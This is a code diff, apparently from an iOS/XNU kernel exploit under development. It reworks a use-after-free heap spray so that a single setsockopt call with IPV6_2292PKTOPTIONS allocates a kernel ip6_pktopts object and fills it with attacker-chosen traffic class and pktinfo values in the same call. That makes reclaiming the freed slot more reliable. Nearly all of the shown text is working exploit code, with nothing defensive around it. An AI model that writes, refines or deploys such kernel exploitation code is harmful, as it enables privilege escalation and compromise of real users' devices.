@@ -896,6 +896,33 @@ static uint8_t g_spray_opts[40];
 static struct in6_pktinfo g_spray_pkt;
 static atomic_int g_pkt_ok;
 static atomic_int g_pkt_spray_ok;
+
+/* One-syscall spray: setsockopt(IPV6_2292PKTOPTIONS) with a cmsg buffer that
+ * carries BOTH IPV6_TCLASS=77 and IPV6_PKTINFO(addr).  ip6_pcbopts() does the
+ * kalloc_type(struct ip6_pktopts) and ip6_setpktopts() fills both fields inside
+ * the same syscall, so a slot reclaimed by this call is immediately complete. */
+static uint8_t *g_spray_ctl;
+static socklen_t g_spray_ctl_len;
+
+static int snd_build_spray_ctl6(const struct in6_pktinfo *pi) {
+    const int tc = 77;
+    size_t need = CMSG_SPACE(sizeof(int)) + CMSG_SPACE(sizeof(struct in6_pktinfo));
+    if (g_spray_ctl == NULL) g_spray_ctl = calloc(1, 256);
+    if (g_spray_ctl == NULL || need > 256) return -1;
+    memset(g_spray_ctl, 0, 256);
+    struct cmsghdr *cm = (struct cmsghdr *)(void *)g_spray_ctl;
+    cm->cmsg_level = IPPROTO_IPV6;
+    cm->cmsg_type = IPV6_TCLASS;
+    cm->cmsg_len = CMSG_LEN(sizeof(int));
+    memcpy(CMSG_DATA(cm), &tc, sizeof(int));
+    cm = (struct cmsghdr *)(void *)(g_spray_ctl + CMSG_SPACE(sizeof(int)));
+    cm->cmsg_level = IPPROTO_IPV6;
+    cm->cmsg_type = IPV6_PKTINFO;
+    cm->cmsg_len = CMSG_LEN(sizeof(struct in6_pktinfo));
+    memcpy(CMSG_DATA(cm), pi, sizeof(struct in6_pktinfo));
+    g_spray_ctl_len = (socklen_t)need;
+    return 0;
+}
 static atomic_int g_spray_ok;
 static atomic_uint_fast64_t g_c2_ns;
 
@@ -969,25 +996,33 @@ static void *snd_closer_thread(void *arg) {
                  * ip6_pcbopt() and allocates struct ip6_pktopts (kalloc_type)
                  * with ip6po_tclass=77. Pool sockets must be reset to
                  * in6p_outputopts==NULL before each round (see snd_pool6_reset). */
-                int tc77 = 77;
                 int pok = 0;
                 int want_pkt = atomic_load_explicit(&g_pkt_ok, memory_order_relaxed);
-                /* per-socket order: PKTINFO first (allocates the ip6_pktopts via
-                 * ip6_pcbopt), then TCLASS=77 on the same opt -- so the opt that
-                 * lands in the freed slot carries BOTH ip6po_pktinfo and tclass 77. */
-                for (int i = 0; i < n; i++) {
-                    int pfd = g_pool_fds[i];
-                    if (pfd < 0) continue;
-                    if (want_pkt &&
-                        setsockopt(pfd, IPPROTO_IPV6, IPV6_PKTINFO, &g_spray_pkt,
-                                   (socklen_t)sizeof g_spray_pkt) == 0) {
-                        pok++;
+                if (want_pkt && g_spray_ctl != NULL) {
+                    /* single syscall per socket: kalloc_type(ip6_pktopts) +
+                     * ip6po_tclass=77 + ip6po_pktinfo=addr, all inside one
+                     * ip6_pcbopts()/ip6_setpktopts() call. */
+                    for (int i = 0; i < n; i++) {
+                        int pfd = g_pool_fds[i];
+                        if (pfd < 0) continue;
+                        if (setsockopt(pfd, IPPROTO_IPV6, SND_IPV6_2292PKTOPTIONS,
+                                       g_spray_ctl, g_spray_ctl_len) == 0) {
+                            pok++;
+                        }
                     }
-                    if (setsockopt(pfd, IPPROTO_IPV6, IPV6_TCLASS, &tc77, (socklen_t)sizeof tc77) == 0) {
-                        ok++;
+                    ok = pok;
+                } else {
+                    int tc77 = 77;
+                    for (int i = 0; i < n; i++) {
+                        int pfd = g_pool_fds[i];
+                        if (pfd >= 0 &&
+                            setsockopt(pfd, IPPROTO_IPV6, IPV6_TCLASS, &tc77,
+                                       (socklen_t)sizeof tc77) == 0) {
+                            ok++;
+                        }
                     }
                 }
-                if (want_pkt) atomic_store_explicit(&g_pkt_spray_ok, pok, memory_order_relaxed);
+                atomic_store_explicit(&g_pkt_spray_ok, pok, memory_order_relaxed);
             } else {
                 for (int i = 0; i < n; i++) {
                     int pfd = g_pool_fds[i];
@@ -2340,6 +2375,10 @@ void ProbeSndReclaim6(void) {
         int pok = snd_pick_spray_addr6(&g_spray_pkt);
         atomic_store(&g_pkt_ok, pok);
         atomic_store(&g_pkt_spray_ok, 0);
+        if (pok) {
+            int bc = snd_build_spray_ctl6(&g_spray_pkt);
+            [[ProbeLog shared] log:@"snduafR6: spray cmsg build rc=%d len=%u", bc, (unsigned)g_spray_ctl_len];
+        }
         const uint8_t *a6 = g_spray_pkt.ipi6_addr.s6_addr;
         [[ProbeLog shared] log:@"snduafR6: pktinfo spray ok=%d addr=%02x%02x:%02x%02x:%02x%02x:%02x%02x:%02x%02x:%02x%02x:%02x%02x:%02x%02x ifindex=%u",
             pok, a6[0],a6[1],a6[2],a6[3],a6[4],a6[5],a6[6],a6[7],a6[8],a6[9],a6[10],a6[11],a6[12],a6[13],a6[14],a6[15],
